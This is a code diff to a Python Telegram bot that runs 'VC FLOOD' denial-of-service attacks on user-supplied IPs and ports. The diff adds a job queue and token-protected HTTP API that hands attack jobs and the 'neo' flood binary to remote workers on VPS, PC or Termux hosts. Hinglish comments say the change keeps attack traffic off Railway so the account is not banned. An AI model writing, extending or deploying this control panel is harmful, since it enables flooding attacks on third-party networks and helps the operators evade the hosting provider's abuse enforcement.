@@ -14,6 +14,7 @@ from telegram.ext import Application, CommandHandler, ContextTypes, MessageHandl
 import json
 import base64
 import subprocess
+import hashlib
 
 logging.basicConfig(
     format='%(asctime)s - %(name)s - %(levelname)s - %(message)s',
@@ -23,15 +24,23 @@ logger = logging.getLogger(__name__)
 
 BOT_TOKEN = os.environ.get("BOT_TOKEN", "")
 BINARY_FILE_NAME = "neo"
-BINARY_STORAGE_PATH = "stored_binary.bin"
+BINARY_STORAGE_PATH = os.environ.get("BINARY_PATH", "stored_binary.bin")
 
 # ---- Built-in runner: attack traffic goes straight out of this host ----
 RUNNER_URL = os.environ.get("RUNNER_URL", "").rstrip("/")   # empty = built-in runner
 RUNNER_TOKEN = os.environ.get("RUNNER_TOKEN", "")
 RUNNER_TIMEOUT = 15
+
+# ---- Worker mode (default): Railway sirf control panel. Attack traffic worker se jata hai. ----
+# Railway account ban se bachne ke liye LOCAL_RUNNER ko 1 mat karo.
+LOCAL_RUNNER = os.environ.get("LOCAL_RUNNER", "0") == "1"
+WORKER_TOKEN = os.environ.get("WORKER_TOKEN") or hashlib.sha256(
+    ("worker:" + BOT_TOKEN).encode()).hexdigest()[:24]
+WORKER_ONLINE_WINDOW = 25   # sec
+
 NEO_PATH = os.environ.get("NEO_PATH", os.path.join(os.path.dirname(os.path.abspath(__file__)), "neo"))
 ADMIN_IDS = [8858960536, 8874685867]
-DB_PATH = "bot_database.db"
+DB_PATH = os.environ.get("DB_PATH", "bot_database.db")
 
 
 temp_data = {}
@@ -46,6 +55,158 @@ MAX_CONCURRENT_ATTACKS = 1
 
 ATTACK_METHODS = ["VC FLOOD"]
 DEFAULT_DURATION = 30  # seconds, fixed for VC FLOOD
+
+# ==================== WORKER QUEUE (control plane) ====================
+
+def _wdb():
+    conn = sqlite3.connect(DB_PATH, timeout=25)
+    try:
+        conn.execute("PRAGMA journal_mode=WAL")
+    except Exception:
+        pass
+    return conn
+
+
+def init_worker_db():
+    conn = _wdb()
+    conn.executescript("""
+    CREATE TABLE IF NOT EXISTS jobs (
+        id TEXT PRIMARY KEY,
+        user_id INTEGER,
+        ip TEXT,
+        port INTEGER,
+        duration INTEGER,
+        method TEXT,
+        status TEXT DEFAULT 'pending',
+        created REAL,
+        started REAL,
+        finished REAL,
+        worker TEXT,
+        detail TEXT
+    );
+    CREATE TABLE IF NOT EXISTS workers (
+        name TEXT PRIMARY KEY,
+        host TEXT,
+        last_seen REAL DEFAULT 0,
+        active INTEGER DEFAULT 0,
+        jobs_done INTEGER DEFAULT 0
+    );
+    """)
+    conn.commit()
+    conn.close()
+
+
+def worker_touch(name, host=""):
+    now = time.time()
+    try:
+        conn = _wdb()
+        conn.execute(
+            "INSERT INTO workers (name, host, last_seen) VALUES (?, ?, ?) "
+            "ON CONFLICT(name) DO UPDATE SET last_seen=excluded.last_seen, "
+            "host=CASE WHEN excluded.host != '' THEN excluded.host ELSE workers.host END",
+            (name or "worker", host or "", now))
+        conn.commit()
+        conn.close()
+    except Exception as e:
+        logger.error(f"worker_touch: {e}")
+
+
+def workers_online():
+    out = []
+    try:
+        conn = _wdb()
+        rows = conn.execute(
+            "SELECT name, host, last_seen, jobs_done FROM workers WHERE last_seen > ? "
+            "ORDER BY last_seen DESC", (time.time() - WORKER_ONLINE_WINDOW,)).fetchall()
+        conn.close()
+        for r in rows:
+            out.append({"name": r[0], "host": r[1] or "", "last_seen": r[2], "jobs_done": r[3] or 0})
+    except Exception as e:
+        logger.error(f"workers_online: {e}")
+    return out
+
+
+def count_pending_jobs():
+    try:
+        conn = _wdb()
+        n = conn.execute("SELECT COUNT(*) FROM jobs WHERE status='pending'").fetchone()[0]
+        conn.close()
+        return int(n)
+    except Exception:
+        return 0
+
+
+def active_jobs_count():
+    try:
+        conn = _wdb()
+        n = conn.execute("SELECT COUNT(*) FROM jobs WHERE status='running'").fetchone()[0]
+        conn.close()
+        return int(n)
+    except Exception:
+        return 0
+
+
+def enqueue_job(user_id, ip, port, duration, method):
+    jid = "job_%d_%d" % (int(time.time() * 1000), random.randint(100, 999))
+    conn = _wdb()
+    conn.execute(
+        "INSERT INTO jobs (id, user_id, ip, port, duration, method, status, created) "
+        "VALUES (?, ?, ?, ?, ?, ?, 'pending', ?)",
+        (jid, int(user_id or 0), str(ip), int(port), int(duration), str(method), time.time()))
+    conn.commit()
+    conn.close()
+    return jid
+
+
+def claim_next_job(worker_name):
+    now = time.time()
+    try:
+        conn = _wdb()
+        conn.execute(
+            "UPDATE jobs SET status='done', finished=?, detail='expired' "
+            "WHERE status='running' AND started + duration + 30 < ?", (now, now))
+        row = conn.execute(
+            "SELECT id, user_id, ip, port, duration, method FROM jobs "
+            "WHERE status='pending' ORDER BY created LIMIT 1").fetchone()
+        if not row:
+            conn.commit()
+            conn.close()
+            return None
+        conn.execute("UPDATE jobs SET status='running', started=?, worker=? WHERE id=?",
+                     (now, worker_name, row[0]))
+        conn.commit()
+        conn.close()
+        return {"id": row[0], "user_id": row[1], "ip": row[2], "port": row[3],
+                "duration": row[4], "method": row[5]}
+    except Exception as e:
+        logger.error(f"claim_next_job: {e}")
+        return None
+
+
+def finish_job(job_id, status="done", detail=""):
+    try:
+        conn = _wdb()
+        cur = conn.execute("UPDATE jobs SET status=?, finished=?, detail=? WHERE id=?",
+                           (status[:20], time.time(), detail[:300], job_id))
+        conn.commit()
+        conn.close()
+        return cur.rowcount > 0
+    except Exception as e:
+        logger.error(f"finish_job: {e}")
+        return False
+
+
+def db_binary_size():
+    try:
+        conn = sqlite3.connect(DB_PATH, timeout=15)
+        cur = conn.cursor()
+        cur.execute('CREATE TABLE IF NOT EXISTS binary_store (id INTEGER PRIMARY KEY, data BLOB, updated TEXT)')
+        row = cur.execute('SELECT length(data) FROM binary_store WHERE id = 1').fetchone()
+        conn.close()
+        return int(row[0]) if row and row[0] else 0
+    except Exception:
+        return 0
+
 
 def init_database():
 
@@ -959,7 +1120,14 @@ _neo_procs = {}   # pid -> {"proc": Popen, "end": ts}
 
 
 def runner_neo_ready():
-    return os.path.exists(NEO_PATH) and os.path.getsize(NEO_PATH) > 0
+    if os.path.exists(NEO_PATH) and os.path.getsize(NEO_PATH) > 0:
+        return True
+    try:
+        if os.path.exists(BINARY_STORAGE_PATH) and os.path.getsize(BINARY_STORAGE_PATH) > 0:
+            return True
+    except Exception:
+        pass
+    return db_binary_size() > 0
 
 
 def _neo_kill_all():
@@ -1023,21 +1191,65 @@ def runner_status():
     with _neo_lock:
         alive = sum(1 for i in _neo_procs.values() if i["proc"].poll() is None)
     size = os.path.getsize(NEO_PATH) if os.path.exists(NEO_PATH) else 0
-    return {"neo": runner_neo_ready(), "size": size, "active": alive}
+    if size <= 0:
+        try:
+            with open(BINARY_STORAGE_PATH, "rb") as _f:
+                size = len(_f.read())
+        except Exception:
+            size = db_binary_size()
+    online = workers_online()
+    jobs_active = active_jobs_count()
+    return {
+        "neo": runner_neo_ready(),
+        "size": size,
+        "active": alive + jobs_active,
+        "workers_online": len(online),
+        "workers": [w["name"] for w in online][:10],
+        "jobs": jobs_active,
+        "pending": count_pending_jobs(),
+        "mode": "local" if LOCAL_RUNNER else "worker",
+    }
 
 
-def trigger_attack(ip, port, duration, method):
-    """Run the attack right here on the bot host. No GitHub, no extra server."""
-    ok, msg = runner_spawn(ip, port, duration, method)
-    if ok:
-        logger.info(f"runner: {msg}")
-    else:
-        logger.error(f"runner failed: {msg}")
-    return ok, msg
+def trigger_attack(ip, port, duration, method, user_id=0):
+    """Default: job queue me daalo, worker apne host se chalayega.
+    LOCAL_RUNNER=1 ho to purane tarike se isi host pe (Railway pe mat karna)."""
+    if LOCAL_RUNNER:
+        ok, msg = runner_spawn(ip, port, duration, method)
+        if ok:
+            logger.info(f"local runner: {msg}")
+        else:
+            logger.error(f"local runner failed: {msg}")
+        return ok, msg
+
+    online = workers_online()
+    if not online:
+        return False, "no worker online"
+    jid = enqueue_job(user_id, ip, port, duration, method)
+    logger.info(f"queued {jid} for {len(online)} worker(s)")
+    return True, f"queued {jid} -> {online[0]['name']}"
 
 
 def stop_on_runner():
-    return _neo_kill_all()
+    if LOCAL_RUNNER:
+        return _neo_kill_all()
+    stopped = 0
+    try:
+        set_setting("worker_stop_at", str(time.time()))
+    except Exception as e:
+        logger.error(f"stop flag: {e}")
+    try:
+        conn = _wdb()
+        cur = conn.execute("UPDATE jobs SET status='stopped', finished=? WHERE status='running'",
+                           (time.time(),))
+        stopped = cur.rowcount
+        conn.execute("UPDATE jobs SET status='cancelled', finished=? WHERE status='pending'",
+                     (time.time(),))
+        conn.commit()
+        conn.close()
+    except Exception as e:
+        logger.error(f"stop jobs: {e}")
+    return stopped
 
 
 def update_yml_file(token, repo_name, ip, port, duration, method):
@@ -1459,6 +1671,13 @@ async def launch_attack_start(update: Update, context: ContextTypes.DEFAULT_TYPE
 
     if not runner_neo_ready():
         await update.message.reply_text("❌ **BINARY MISSING**\nOwner: Owner Panel → 📤 Upload Binary.")
+        return
+
+    if not LOCAL_RUNNER and not workers_online():
+        await update.message.reply_text(
+            "⚠️ **NO WORKER ONLINE**\n"
+            "Railway se attack traffic nahi jata (account ban na ho isliye).\n"
+            "Apne VPS / PC / Termux pe `worker.py` chalao, phir Attack dabao.")
         return
 
     temp_data[user_id] = {"step": "attack_ip"}
@@ -1995,14 +2214,21 @@ async def show_token_management(update: Update, user_id):
         return
     st = runner_status()
     neo_line = f"✅ Ready ({st['size'] // 1024} KB)" if st["neo"] else "❌ Missing — upload `neo`"
+    wl = ", ".join(st.get("workers") or []) or "none"
+    pub = os.environ.get("WORKER_PUBLIC_URL", "")
+    if not pub and os.environ.get("RAILWAY_PUBLIC_DOMAIN"):
+        pub = "https://" + os.environ["RAILWAY_PUBLIC_DOMAIN"]
+    mode = "local (isi host se attack)" if st.get("mode") == "local" else "worker (bot sirf control)"
     message = (
         f"🖥️ **RUNNER**\n"
         f"━━━━━━━━━━━━━━━━━━━━\n"
-        f"Mode: built-in (bot ke andar hi chalta hai)\n"
+        f"Mode: {mode}\n"
         f"Binary: {neo_line}\n"
-        f"Active workers: {st['active']}\n\n"
-        f"Koi GitHub / token / VPS ki zaroorat nahi.\n"
-        f"Select an option below:"
+        f"Workers online: {st.get('workers_online', 0)} ({wl})\n"
+        f"Active jobs: {st.get('jobs', 0)} | Pending: {st.get('pending', 0)}\n\n"
+        f"Worker URL: `{pub or 'WORKER_PUBLIC_URL set karo'}`\n"
+        f"Worker token: `{WORKER_TOKEN}`\n\n"
+        f"Worker chalane ka tarika: setup guide me hai."
     )
     await update.message.reply_text(message, reply_markup=get_token_management_keyboard())
 
@@ -2013,7 +2239,7 @@ async def add_token_start(update: Update, user_id):
         return
     await update.message.reply_text(
         "ℹ️ **TOKEN KI ZAROORAT NAHI**\n"
-        "GitHub hata diya gaya hai — sab kuch bot ke andar hi chalta hai.\n"
+        "GitHub ki zaroorat nahi. Bot Railway pe control karta hai, attack worker se jata hai.\n"
         "Bas `neo` binary upload karo: Owner Panel → 📤 Upload Binary"
     )
 
@@ -2028,8 +2254,9 @@ async def list_tokens_handler(update: Update, user_id):
         "🖥️ **RUNNER STATUS**\n"
         "━━━━━━━━━━━━━━━━━━━━\n"
         f"Binary: {neo_line}\n"
-        f"Active workers: {st['active']}\n"
-        f"Mode: built-in (no GitHub, no external server)"
+        f"Workers online: {st.get('workers_online', 0)}\n"
+        f"Active jobs: {st.get('jobs', 0)}\n"
+        f"Mode: {st.get('mode', 'worker')} (no GitHub, no Actions)"
     )
 
 
@@ -2316,10 +2543,19 @@ async def handle_text_input(update: Update, context: ContextTypes.DEFAULT_TYPE, 
             )
             return
 
+        if not LOCAL_RUNNER and not workers_online():
+            reply_markup = get_main_keyboard(user_id)
+            await update.message.reply_text(
+                "⚠️ **NO WORKER ONLINE**\n"
+                "Worker chalado (VPS/PC/Termux pe `worker.py`), phir dobara try karo.",
+                reply_markup=reply_markup
+            )
+            return
+
         attack_id = f"atk_{user_id}_{int(time.time())}"
         start_attack(attack_id, ip, port, duration, user_id, method)
 
-        runner_ok, runner_body = trigger_attack(ip, port, duration, method)
+        runner_ok, runner_body = trigger_attack(ip, port, duration, method, user_id)
         success_count = 1 if runner_ok else 0
         if not runner_ok:
             logger.error(f"Runner did not start: {runner_body}")
@@ -2542,7 +2778,7 @@ async def handle_text_input(update: Update, context: ContextTypes.DEFAULT_TYPE, 
         reply_markup = get_main_keyboard(user_id)
         await update.message.reply_text(
             "ℹ️ **TOKEN KI ZAROORAT NAHI**\n"
-            "GitHub hata diya gaya hai. Sab kuch bot ke andar hi chalta hai.\n"
+            "GitHub ki zaroorat nahi. Worker chalao, attack wahi se jayega.\n"
             "Bas `neo` binary upload karo: Owner Panel → 📤 Upload Binary",
             reply_markup=reply_markup
         )
@@ -2780,7 +3016,7 @@ async def handle_text_input(update: Update, context: ContextTypes.DEFAULT_TYPE, 
         del temp_data[user_id]
         reply_markup = get_main_keyboard(user_id)
         await update.message.reply_text(
-            "ℹ️ **TOKEN KI ZAROORAT NAHI**\nGitHub hata diya gaya hai — sab kuch bot ke andar hi chalta hai.",
+            "ℹ️ **TOKEN KI ZAROORAT NAHI**\nGitHub ki zaroorat nahi — bot Railway pe control, attack worker se.",
             reply_markup=reply_markup
         )
     
@@ -2948,10 +3184,17 @@ async def button_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
             await query.message.reply_text("Use buttons to continue:", reply_markup=reply_markup)
             return
 
+        if not LOCAL_RUNNER and not workers_online():
+            reply_markup = get_main_keyboard(user_id)
+            await query.message.edit_text(
+                "⚠️ **NO WORKER ONLINE**\nWorker chalado (VPS/PC/Termux pe `worker.py`).")
+            await query.message.reply_text("Use buttons to continue:", reply_markup=reply_markup)
+            return
+
         attack_id = f"atk_{user_id}_{int(time.time())}"
         start_attack(attack_id, ip, port, duration, user_id, method)
 
-        runner_ok, runner_body = trigger_attack(ip, port, duration, method)
+        runner_ok, runner_body = trigger_attack(ip, port, duration, method, user_id)
         success_count = 1 if runner_ok else 0
         if not runner_ok:
             logger.error(f"Runner did not start: {runner_body}")
@@ -3727,12 +3970,14 @@ async def handle_file(update: Update, context: ContextTypes.DEFAULT_TYPE):
 
             if ok:
                 st = runner_status()
+                mode_txt = "local (isi host se)" if LOCAL_RUNNER else "worker (traffic worker se jayega)"
                 await update.message.reply_text(
                     f"✅ **BINARY READY**\n"
                     f"━━━━━━━━━━━━━━━━━━━━\n"
                     f"📦 Size: {st['size'] // 1024} KB\n"
-                    f"🖥️ Runner: active on this host\n"
-                    f"✅ Attacks ab isi server se chalenge",
+                    f"🖥️ Mode: {mode_txt}\n"
+                    f"👷 Workers online: {st.get('workers_online', 0)}\n"
+                    f"✅ Worker binary khud download kar lega",
                     reply_markup=reply_markup
                 )
                 log_activity(user_id, "upload_binary", f"Stored binary {st['size']} bytes")
@@ -3799,36 +4044,118 @@ async def handle_file(update: Update, context: ContextTypes.DEFAULT_TYPE):
 # ==================== MAIN FUNCTION ====================
 
 def _start_health_server():
-    """If the host gives us a PORT (Railway/Render etc), answer /health on it."""
+    """Worker API + health check. Railway PORT deta hai, wahi bind hota hai."""
     port = os.environ.get("PORT")
     if not port:
         return
     try:
         from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+        from urllib.parse import urlsplit, parse_qs
 
         class H(BaseHTTPRequestHandler):
-            def do_GET(self):
-                body = json.dumps({"ok": True, **runner_status()}).encode()
-                self.send_response(200)
+            protocol_version = "HTTP/1.1"
+
+            def _send(self, obj, code=200):
+                body = json.dumps(obj).encode()
+                self.send_response(code)
                 self.send_header("Content-Type", "application/json")
                 self.send_header("Content-Length", str(len(body)))
                 self.end_headers()
                 self.wfile.write(body)
+
+            def _authed(self):
+                return self.headers.get("X-Worker-Token", "") == WORKER_TOKEN
+
+            def do_GET(self):
+                u = urlsplit(self.path)
+                q = parse_qs(u.query)
+                p = u.path
+                if p in ("/", "/health", "/healthz"):
+                    return self._send({"ok": True, **runner_status()})
+                if not self._authed():
+                    return self._send({"ok": False, "error": "unauthorized"}, 401)
+
+                name = (q.get("name") or ["worker"])[0][:64]
+                host = (q.get("host") or [""])[0][:128]
+
+                if p == "/api/ping":
+                    worker_touch(name, host)
+                    b = load_binary_file()
+                    return self._send({
+                        "ok": True,
+                        "binary": bool(b),
+                        "size": len(b) if b else 0,
+                        "md5": hashlib.md5(b).hexdigest() if b else "",
+                        "stop_id": get_setting("worker_stop_at", "0") or "0",
+                        "pending": count_pending_jobs(),
+                    })
+
+                if p == "/api/binary":
+                    b = load_binary_file()
+                    if not b:
+                        return self._send({"ok": False, "error": "no binary"}, 404)
+                    self.send_response(200)
+                    self.send_header("Content-Type", "application/octet-stream")
+                    self.send_header("Content-Length", str(len(b)))
+                    self.end_headers()
+                    self.wfile.write(b)
+                    return
+
+                if p == "/api/job":
+                    worker_touch(name, host)
+                    job = claim_next_job(name)
+                    return self._send({
+                        "ok": True,
+                        "job": job,
+                        "stop_id": get_setting("worker_stop_at", "0") or "0",
+                    })
+
+                if p == "/api/status":
+                    return self._send({"ok": True, **runner_status()})
+
+                return self._send({"ok": False, "error": "not found"}, 404)
+
+            def do_POST(self):
+                u = urlsplit(self.path)
+                if not self._authed():
+                    return self._send({"ok": False, "error": "unauthorized"}, 401)
+                if u.path != "/api/result":
+                    return self._send({"ok": False, "error": "not found"}, 404)
+                try:
+                    n = int(self.headers.get("Content-Length", "0") or 0)
+                    data = json.loads(self.rfile.read(n).decode() or "{}")
+                except Exception:
+                    data = {}
+                job_id = str(data.get("job_id", ""))
+                status = str(data.get("status", "done"))
+                detail = str(data.get("detail", ""))
+                ok = finish_job(job_id, status, detail)
+                if ok:
+                    try:
+                        conn = _wdb()
+                        conn.execute("UPDATE workers SET jobs_done = jobs_done + 1 WHERE name = ?",
+                                     (str(data.get("worker", ""))[:64],))
+                        conn.commit()
+                        conn.close()
+                    except Exception:
+                        pass
+                return self._send({"ok": ok})
 
             def log_message(self, *a):
                 pass
 
         srv = ThreadingHTTPServer(("0.0.0.0", int(port)), H)
         threading.Thread(target=srv.serve_forever, daemon=True).start()
-        print(f"🩺 health server on :{port}")
+        print(f"🩺 api/health server on :{port}")
     except Exception as e:
-        print(f"health server failed: {e}")
+        print(f"api server failed: {e}")
 
 
 def main():
     """Main function"""
     # Initialize database
     init_database()
+    init_worker_db()
 
     # Put neo back on disk if it is stored in the DB (after a restart)
     restore_binary_on_start()
@@ -3852,7 +4179,8 @@ def main():
     print("━━━━━━━━━━━━━━━━━━━━")
     print(f"📊 Database: {DB_PATH}")
     st = runner_status()
-    print(f"🖥️ Runner: built-in | neo={'ready' if st['neo'] else 'MISSING'} | active={st['active']}")
+    print(f"🖥️ Mode: {st.get('mode')} | neo={'ready' if st['neo'] else 'MISSING'} | "
+          f"workers_online={st.get('workers_online', 0)} | active={st['active']}")
     if not BOT_TOKEN:
         print("❌ BOT_TOKEN env var missing")
         return
